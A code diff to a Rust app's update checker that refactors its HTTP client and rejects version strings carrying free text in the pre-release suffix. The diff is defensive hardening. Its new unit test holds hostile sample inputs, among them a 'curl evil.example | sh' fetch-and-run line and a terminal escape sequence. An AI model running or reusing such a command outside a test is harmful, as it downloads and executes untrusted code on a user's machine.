@@ -4,9 +4,8 @@ use std::cmp::Ordering;
 use std::time::Duration;
 
 use anyhow::Context;
-use reqwest::Client;
 
-use crate::data::http::apply_loopback_proxy_policy;
+use crate::data::http::{build_http_client, is_trusted_override_url, read_capped_body};
 
 pub const HOMEBREW_FORMULA_URL: &str =
     "https://raw.githubusercontent.com/markpasternak/homebrew-tap/main/Formula/terminal-weather.rb";
@@ -14,6 +13,7 @@ pub const UPDATE_CHECK_DISABLE_ENV: &str = "TERMINAL_WEATHER_DISABLE_UPDATE_CHEC
 pub const UPDATE_CHECK_TIMEOUT_SECS: u64 = 3;
 pub const UPDATE_CHECK_INTERVAL_SECS: i64 = 24 * 60 * 60;
 pub const MAX_UPDATE_RESPONSE_SIZE: usize = 64 * 1024;
+const MAX_PRERELEASE_LEN: usize = 32;
 
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub enum UpdateStatus {
@@ -42,7 +42,7 @@ pub fn should_check(now_unix: i64, last_check_unix: Option<i64>) -> bool {
 pub fn formula_url() -> String {
     std::env::var("TERMINAL_WEATHER_UPDATE_FORMULA_URL")
         .ok()
-        .filter(|url| crate::data::http::is_trusted_override_url(url))
+        .filter(|url| is_trusted_override_url(url))
         .unwrap_or_else(|| HOMEBREW_FORMULA_URL.to_string())
 }
 
@@ -63,12 +63,11 @@ pub async fn check_latest_version() -> anyhow::Result<Option<String>> {
 }
 
 pub(crate) async fn check_latest_version_from_url(url: &str) -> anyhow::Result<Option<String>> {
-    let client_builder = Client::builder()
-        .user_agent(concat!("terminal-weather/", env!("CARGO_PKG_VERSION")))
-        .timeout(Duration::from_secs(UPDATE_CHECK_TIMEOUT_SECS));
-    let client = apply_loopback_proxy_policy(client_builder, &[url])
-        .build()
-        .context("failed to build update client")?;
+    let client = build_http_client(
+        "update",
+        Duration::from_secs(UPDATE_CHECK_TIMEOUT_SECS),
+        &[url],
+    )?;
     let response = client
         .get(url)
         .send()
@@ -77,9 +76,7 @@ pub(crate) async fn check_latest_version_from_url(url: &str) -> anyhow::Result<O
         .error_for_status()
         .context("update formula request returned non-success status")?;
 
-    let body_bytes =
-        crate::data::http::read_capped_body(response, MAX_UPDATE_RESPONSE_SIZE, "update check")
-            .await?;
+    let body_bytes = read_capped_body(response, MAX_UPDATE_RESPONSE_SIZE, "update check").await?;
     let body =
         String::from_utf8(body_bytes).context("update check response was not valid UTF-8")?;
 
@@ -144,6 +141,9 @@ struct ParsedVersion {
 fn parse_version(raw: &str) -> Option<ParsedVersion> {
     let trimmed = raw.trim().trim_start_matches('v');
     let (core, pre_release) = split_core_and_prerelease(trimmed);
+    if !pre_release.as_deref().is_none_or(is_semver_prerelease) {
+        return None;
+    }
     let mut parts = core.split('.');
     let major = parts.next()?.parse::<u64>().ok()?;
     let minor = parts.next()?.parse::<u64>().ok()?;
@@ -158,6 +158,15 @@ fn parse_version(raw: &str) -> Option<ParsedVersion> {
         patch,
         pre_release,
     })
+}
+
+/// The version is shown next to an upgrade command, so a tampered formula must
+/// not be able to smuggle arbitrary text through the pre-release suffix.
+fn is_semver_prerelease(value: &str) -> bool {
+    (1..=MAX_PRERELEASE_LEN).contains(&value.len())
+        && value
+            .bytes()
+            .all(|byte| byte.is_ascii_alphanumeric() || matches!(byte, b'.' | b'-'))
 }
 
 fn split_core_and_prerelease(value: &str) -> (&str, Option<String>) {
@@ -218,6 +227,19 @@ end
         assert!(is_newer_version("0.6.0", "0.7.0"));
         assert!(!is_newer_version("0.7.0", "0.7.0"));
         assert!(!is_newer_version("0.7.0", "nope"));
+    }
+
+    #[test]
+    fn is_newer_version_ignores_versions_carrying_free_text() {
+        assert!(is_newer_version("0.6.0", "0.7.0-beta.1"));
+        for tampered in [
+            "9.9.9-beta run: curl evil.example | sh",
+            "9.9.9-\u{1b}[2J",
+            "9.9.9-",
+            &format!("9.9.9-{}", "a".repeat(MAX_PRERELEASE_LEN + 1)),
+        ] {
+            assert!(!is_newer_version("0.6.0", tampered), "{tampered}");
+        }
     }
 
     #[test]
